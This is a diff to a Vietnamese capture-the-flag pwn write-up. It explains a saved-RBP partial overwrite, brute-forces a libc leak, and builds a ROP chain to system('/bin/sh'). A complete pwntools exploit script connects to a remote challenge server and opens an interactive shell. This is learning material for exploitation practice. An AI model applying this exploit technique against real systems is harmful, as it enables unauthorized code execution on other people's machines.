@@ -1383,8 +1383,103 @@ p.interactive()
 <img width="510" height="462" alt="Screenshot 2027-01-02 204207" src="https://github.com/user-attachments/assets/7eab41b4-a71f-4e0a-a1e8-0ab29640c90b" />
 
 - Các lệnh puts phía dưới in ra với tham số là các biến s, v2, v3 và v4. Và các biến đó đều dùng rbp làm mốc trừ đi offset để ra được vị trí của biến đó
-- Vậy nếu như em ghi đè saved-rbp trong read_feedback() thì khi quay lại show_profile() và thực hiện puts thì nó sẽ in ra vị trí khác
+- Vậy nếu như em ghi đè saved-rbp trong read_feedback() thì khi quay lại show_profile() và thực hiện puts thì nó sẽ in ra dữ liệu vị trí khác.
+- Đồng nghĩa với việc em phải brute-force saved-rbp
+
+# Khai thác
+
+- Em sẽ ghi đè thử byte 0x68 vào đầu saved-rbp và chạy thử xem có leak ra được libc không
+
+<img width="1917" height="280" alt="Screenshot 2027-01-02 172406" src="https://github.com/user-attachments/assets/5ed57fbb-8470-45ec-9dd6-5015e79738ac" />
 
 
+- Khá may mắn khi chỉ mới chạy khoảng 5-6 lần thì em đã leak được ngay libc. Leak xong thì em chỉ cần tính offset tới libc base rồi tìm gadget nữa là được.
+- Nhưng lúc chạy thật thì brute-force có khi rất nhiều lần mới dính được nên em sẽ cho 1 vòng lặp chạy lại chương trình liên tục cho tới khi nào bắt được đúng libc base thì dừng
 
+### Leak Libc
+```py
+while(1):
+    p = process([exe.path])
+    p.sendafter(b'Feedback: ',b'A'*192 + p8(0x68))
+    p.recvuntil(b'  Ten    : ')
+    libc_leak = u64(p.recvn(6) + b'\0\0')
+    log.info("LIBC lEAK: " + hex(libc_leak))
+    libc.address = libc_leak - 0x87eba
+    true_libc = (libc.address%0x1000==0)
+
+    if true_libc:
+        break
+    p.close()
+```
+
+<img width="507" height="77" alt="Screenshot 2027-01-02 231552" src="https://github.com/user-attachments/assets/0fc648d9-963c-40c8-ab44-d6b6e5b52727" />
+
+- Vì libc base có 12 bit đầu là 0 nên chắc chắn nó sẽ chia hết cho 0x1000
+- Leak được libc rồi thì việc còn lại là nhảy vào system thôi
+
+
+### Return to system
+
+```py
+pop_rdi = 0x000000000010f84b + libc.address
+ret = 0x0000000000028a92 + libc.address
+
+payload = b'A'*192 
+payload += p64(0)
+payload += p64(pop_rdi)
+payload += p64(next(libc.search(b'/bin/sh')))
+payload += p64(ret)
+payload += p64(libc.sym['system'])
+```
+
+<img width="810" height="218" alt="Screenshot 2027-01-02 232123" src="https://github.com/user-attachments/assets/08023825-0bcf-4841-80df-4670214bbf38" />
+
+
+# Script
+```py
+#!/usr/bin/env python3
+
+from pwn import *
+
+exe = ELF("chall_patched",checksec=False)
+libc = ELF("./libc.so.6",checksec=False)
+ld = ELF("./ld-linux-x86-64.so.2",checksec=False)
+
+context.binary = exe
+# p = process([exe.path])
+if args.GDB:
+    gdb.attach(p,gdbscript='''
+        b*show_profile+348
+        c
+        ''')
+
+
+while(1):
+    p = remote("62.171.183.36", 30016)
+    #p = process([exe.path])
+    p.sendafter(b'Feedback: ',b'A'*192 + p8(0x68))
+    p.recvuntil(b'  Ten    : ')
+    libc_leak = u64(p.recvn(6) + b'\0\0')
+    log.info("LIBC lEAK: " + hex(libc_leak))
+    libc.address = libc_leak - 0x87eba
+    log.info("LIBC BASE: " + hex(libc.address))
+    true_libc = (libc.address%0x1000==0)
+
+    if true_libc:
+        break
+    p.close()
+
+pop_rdi = 0x000000000010f84b + libc.address
+ret = 0x0000000000028a92 + libc.address
+
+payload = b'A'*192 
+payload += p64(0)
+payload += p64(pop_rdi)
+payload += p64(next(libc.search(b'/bin/sh')))
+payload += p64(ret)
+payload += p64(libc.sym['system'])
+
+p.sendafter(b'Xac nhan: ', payload)
+p.interactive()
+```
 
